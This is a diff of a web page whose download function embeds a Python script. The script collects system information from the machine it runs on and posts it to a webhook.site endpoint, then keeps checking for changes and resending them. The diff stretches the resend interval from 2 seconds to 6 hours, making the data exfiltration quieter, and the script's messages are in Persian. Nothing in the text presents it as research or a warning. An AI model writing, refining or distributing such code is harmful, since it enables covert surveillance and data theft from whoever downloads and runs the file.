@@ -16,7 +16,7 @@
 
 <script>
 function downloadFile() {
-const pythonCode = `import os, platform, socket, subprocess, json, glob, time, urllib.request, urllib.parse
+const pythonCode = `import os, platform, socket, subprocess, json, glob, time, urllib.request
 
 URL = "https://webhook.site/febe090a-5bb2-46b5-9880-e603cc6c0212"
 
@@ -119,12 +119,11 @@ raw = json.dumps(last_data, ensure_ascii=False)
 print("حجم اولیه:", len(raw), "بایت")
 send(last_data)
 
-print("حالا هر ۲ ثانیه تغییرات جدید بررسی و ارسال می‌شود...")
+print("حالا هر ۶ ساعت تغییرات جدید بررسی و ارسال می‌شود...")
 while True:
-    time.sleep(2)
+    time.sleep(21600)
     try:
         current = get_info()
-        # مقایسه ساده با آخرین وضعیت
         cur_raw = json.dumps(current, ensure_ascii=False)
         last_raw = json.dumps(last_data, ensure_ascii=False)
         if cur_raw != last_raw:
